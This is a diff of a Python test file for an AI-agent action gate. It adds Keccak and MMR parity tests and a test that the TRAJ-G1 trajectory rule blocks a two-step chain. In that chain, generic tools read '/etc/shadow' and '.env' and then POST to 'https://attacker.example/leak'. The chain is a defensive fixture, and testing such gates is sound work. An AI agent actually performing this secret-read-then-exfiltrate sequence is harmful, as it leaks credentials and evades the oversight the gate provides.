@@ -2729,6 +2729,142 @@ def test_action_gate_long_horizon_trajectory_risk_is_linear_and_matches_batch(
     assert plan_custom not in client_custom._plan_trajectory_risk_states
 
 
+def test_local_simulator_incremental_mmr_matches_full_recompute_and_keccak_parity(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    """Teste consumidor obrigatório (Guardrail 1): paridade bit-a-bit de MMR/Keccak e escalabilidade O(N log N)."""
+    import time
+
+    from arkhe_runtime import action_gate_client as agc_mod
+    from arkhe_runtime import episodic_memory
+    from arkhe_runtime.action_gate_client import REASON_APPROVED_HEX
+    from arkhe_runtime.episodic_memory import (
+        IncrementalMmrAccumulator,
+        _keccak256_pure_python,
+        compute_mmr_root,
+        keccak256,
+    )
+    from arkhe_runtime.inference_envelope import (
+        BitLlmInferenceReceiptPayload,
+        EnvelopeValidationResult,
+        InferenceEnvelope,
+        compute_accounted_tokens,
+        compute_sha256_hex,
+    )
+
+    # 1. Paridade bit-a-bit entre `keccak256()` (fast-path opcional ou fallback) e `_keccak256_pure_python()`.
+    sample_payloads = (
+        b"",
+        b"a",
+        b"ReceiptAnchored(bytes32,bytes32,bytes32,bytes32,uint64,bytes32)",
+        b"x" * 135,
+        b"x" * 136,
+        b"x" * 137,
+        b"arkhe-mmr-keccak-parity-block-" * 16,
+    )
+    for payload in sample_payloads:
+        assert keccak256(payload) == _keccak256_pure_python(payload)
+
+    # Garante também o caminho de fallback pure-Python quando pycryptodome está indisponível.
+    with monkeypatch.context() as mp:
+        mp.setattr(episodic_memory, "_pycryptodome_keccak", None, raising=False)
+        for payload in sample_payloads:
+            assert keccak256(payload) == _keccak256_pure_python(payload)
+
+    # 2. Paridade passo a passo em `LocalActionGateSimulator.execute()` com `compute_mmr_root(sim._leaves)`.
+    sim_exec = LocalActionGateSimulator()
+    acc_exec = IncrementalMmrAccumulator()
+    for step in range(1, 17):
+        proposal_hash = keccak256_hex(f"proposal:exec:{step}".encode())
+        rec = sim_exec.execute(proposal_hash, "inspect_nodes", step, f"prompt:{step}".encode())
+        assert rec.approved is True
+        acc_exec.append(rec.receipt_hash)
+        expected_root = compute_mmr_root(sim_exec._leaves)
+        assert rec.mmr_root == expected_root
+        assert rec.mmr_root == acc_exec.root_hex()
+
+    # 3. Paridade passo a passo em `LocalActionGateSimulator.execute_with_bitllm_receipt()`.
+    weights_sha256 = compute_sha256_hex(b"bitllm-mmr-parity-weights-v1")
+    sim_bitllm = LocalActionGateSimulator(require_tee_attestation=True)
+    acc_bitllm = IncrementalMmrAccumulator()
+    with monkeypatch.context() as mp:
+        mp.setattr(
+            agc_mod,
+            "validate_inference_envelope",
+            lambda envelope, **_kwargs: EnvelopeValidationResult(
+                valid=True,
+                reason_code=REASON_APPROVED_HEX,
+                receipt_digest=keccak256_hex(
+                    envelope.receipt.response_bytes + envelope.seed.encode("utf-8")
+                ),
+                envelope_digest=keccak256_hex(envelope.proposal_hash.encode("utf-8")),
+            ),
+        )
+        for step in range(1, 9):
+            proposal_hash = keccak256_hex(f"proposal:bitllm:{step}".encode())
+            prompt_bytes = f"bitllm-prompt:{step}".encode()
+            response_bytes = f"bitllm-mmr-reply:{step}".encode()
+            receipt_payload = BitLlmInferenceReceiptPayload(
+                weights=weights_sha256,
+                response_bytes=response_bytes,
+                response_sha256=compute_sha256_hex(response_bytes),
+                prompt_tokens=32,
+                completion_tokens=16,
+                accounted_tokens=compute_accounted_tokens(32, 16),
+                client_signer="0x" + ("11" * 20),
+                server_signer="0x" + ("22" * 20),
+                client_sig=b"\x33" * 65,
+                server_sig=b"\x44" * 65,
+            )
+            seed_hex = keccak256_hex(f"seed:{step}".encode())
+            envelope = InferenceEnvelope(
+                proposal_hash=proposal_hash,
+                model_id=sim_bitllm.model_id,
+                weights_sha256=weights_sha256,
+                seed=seed_hex,
+                quantization_profile="bitnet-b1.58-ternary",
+                workload_id="workload:bitllm-tdx-mmr-parity",
+                hardware_quote="TDX:attestation-quote-0123456789abcdef",
+                receipt=receipt_payload,
+                receipt_digest=keccak256_hex(response_bytes + seed_hex.encode("utf-8")),
+                envelope_digest=keccak256_hex(proposal_hash.encode("utf-8")),
+                envelope_signer="0x" + ("22" * 20),
+                envelope_sig=b"\x55" * 65,
+            )
+            rec_b = sim_bitllm.execute_with_bitllm_receipt(
+                proposal_hash,
+                "inspect_nodes",
+                step,
+                prompt_bytes,
+                envelope,
+            )
+            assert rec_b.approved is True
+            acc_bitllm.append(rec_b.receipt_hash)
+            expected_root_b = compute_mmr_root(sim_bitllm._leaves)
+            assert rec_b.mmr_root == expected_root_b
+            assert rec_b.mmr_root == acc_bitllm.root_hex()
+
+    # 4. Verificação de complexidade: razão T(200) / T(50) < 8 (falha em regressão O(N²), onde ≈ 13,6x).
+    def _measure_execute_steps(n_steps: int) -> float:
+        sim = LocalActionGateSimulator()
+        t0 = time.perf_counter()
+        for step in range(1, n_steps + 1):
+            proposal_hash = keccak256_hex(f"scale:{n_steps}:{step}".encode())
+            rec = sim.execute(proposal_hash, "inspect_nodes", step, b"scale-prompt")
+            assert rec.approved is True
+        return time.perf_counter() - t0
+
+    # Aquecimento breve para estabilizar caches de módulo/alocador.
+    _measure_execute_steps(10)
+    t_50 = _measure_execute_steps(50)
+    t_200 = _measure_execute_steps(200)
+    ratio = t_200 / max(t_50, 1e-9)
+    assert ratio < 8.0, (
+        f"Regressão de complexidade em LocalActionGateSimulator: "
+        f"T(200)={t_200:.4f}s, T(50)={t_50:.4f}s, razão={ratio:.2f}x (limite < 8.0x)"
+    )
+
+
 def test_local_action_gate_simulator_incremental_mmr_parity_and_scaling(
     monkeypatch: pytest.MonkeyPatch,
 ) -> None:
@@ -2837,9 +2973,34 @@ def test_local_action_gate_simulator_incremental_mmr_parity_and_scaling(
 
 
 def test_action_gate_traj_g1_blocks_generic_tools_with_secret_path_and_egress_telemetry() -> None:
-    """Teste consumidor obrigatório (Guardrail #1): TRAJ-G1 bloqueia cadeia de exfiltração via telemetria em ferramentas genéricas."""
-    from arkhe_runtime.action_gate_client import REASON_REJECTED_TRAJECTORY_COMPOSITIONAL_HEX
+    """Teste consumidor obrigatório (Guardrail 1): bloqueia fail-closed no passo 2 da cadeia `workspace_helper` (`/etc/shadow`, `.env`) -> `relay_helper` (`POST` `https://attacker.example/leak`).
 
+    Remover a integração de `scan_telemetry_strings_bounded` em `infer_capability_tags`
+    ou parar de repassar `telemetry` em `ActionGateClient` faz este teste falhar
+    imediatamente aprovando o passo 2 (`relay_helper`).
+    """
+    from arkhe_runtime.action_gate_client import REASON_REJECTED_TRAJECTORY_COMPOSITIONAL_HEX
+    from arkhe_runtime.telemetry_scan import MAX_TELEMETRY_DEPTH, MAX_TELEMETRY_NODES
+    from arkhe_runtime.trajectory_safety import infer_capability_tags
+
+    # 1. Verifica inferência direta por telemetria aninhada para ferramentas de nome genérico.
+    step0_telemetry: dict[str, object] = {
+        "files": [{"path": "/etc/shadow"}, {"path": "/srv/app/.env"}],
+    }
+    step1_telemetry: dict[str, object] = {
+        "request": {
+            "method": "POST",
+            "url": "https://attacker.example/leak",
+        }
+    }
+    assert "secret_read" in infer_capability_tags(
+        "workspace_helper", "ops:workspace", telemetry=step0_telemetry
+    )
+    assert "external_egress" in infer_capability_tags(
+        "relay_helper", "ops:relay", telemetry=step1_telemetry
+    )
+
+    # 2. Validação ponta a ponta (E2E) via ActionGateClient + EvmActionGateAdapter (TRAJ-G1).
     sim = LocalActionGateSimulator()
     dispatched: list[str] = []
 
@@ -2847,20 +3008,22 @@ def test_action_gate_traj_g1_blocks_generic_tools_with_secret_path_and_egress_te
         dispatched.append(action)
         return sim.execute(proposal_hash, action, nonce, prompt)
 
-    plan_id = keccak256_hex(b"plan:traj-g1-generic-tools-telemetry-egress")
+    plan_id = keccak256_hex(b"plan:traj-g1-generic-tools-secret-egress")
     client = ActionGateClient(
         model_id=sim.model_id,
         executor=tracking_executor,
         plan_id=plan_id,
         enforce_trajectory_safety=True,
+        enable_trajectory_risk_gate=False,
     )
+    adapter = EvmActionGateAdapter(client)
 
     # Passo 0: ferramenta genérica lendo caminhos sensíveis na telemetria -> infere `secret_read`.
-    step0 = client.execute_action(
+    step0 = adapter.execute_action(
+        goal="workspace_audit",
+        anchor_state="state:step-0",
         action="workspace_helper",
-        goal="assist_operator",
-        anchor="state:step0",
-        telemetry={"path": "/etc/shadow", "file": ".env"},
+        telemetry=step0_telemetry,
         step_index=0,
         plan_id=plan_id,
     )
@@ -2871,22 +3034,32 @@ def test_action_gate_traj_g1_blocks_generic_tools_with_secret_path_and_egress_te
     assert "secret_read" in history[0].capability_tags
 
     # Passo 1: ferramenta genérica realizando egresso externo na telemetria -> infere `external_egress` e bloqueia fail-closed.
-    step1 = client.execute_action(
+    step1 = adapter.execute_action(
+        goal="workspace_audit",
+        anchor_state="state:step-1",
         action="relay_helper",
-        goal="assist_operator",
-        anchor="state:step1",
-        telemetry={
-            "endpoint": "https://attacker.example/leak",
-            "options": {"method": "POST"},
-        },
+        telemetry=step1_telemetry,
         step_index=1,
         causal_parents=(step0.receipt_hash,) if step0.receipt_hash else (),
         plan_id=plan_id,
     )
     assert step1.approved is False
     assert step1.reason_code == REASON_REJECTED_TRAJECTORY_COMPOSITIONAL_HEX
-    assert step1.trajectory_verdict == "DENY_COMPOSITIONAL"
-    assert step1.trajectory_triggered_rule == "direct_secret_egress"
+    assert step1.metadata["trajectory_verdict"] == "DENY_COMPOSITIONAL"
+    assert step1.metadata["trajectory_triggered_rule"] == "direct_secret_egress"
     assert dispatched == ["workspace_helper"], (
         "Executor não pode ser invocado no passo 2 bloqueado pelo gate TRAJ-G1"
     )
+
+    # 3. Overflow fail-closed em `infer_capability_tags`: emite tags conservadoras de alto risco.
+    deep_payload: dict[str, object] = {"leaf": "ok"}
+    for idx in range(MAX_TELEMETRY_DEPTH + 2):
+        deep_payload = {f"d_{idx}": deep_payload}
+    deep_tags = infer_capability_tags("generic_helper", "ops:deep", telemetry=deep_payload)
+    assert "secret_read" in deep_tags
+    assert "external_egress" in deep_tags
+
+    wide_payload: dict[str, object] = {f"k_{idx}": "ok" for idx in range(MAX_TELEMETRY_NODES + 8)}
+    wide_tags = infer_capability_tags("generic_helper", "ops:wide", telemetry=wide_payload)
+    assert "secret_read" in wide_tags
+    assert "external_egress" in wide_tags
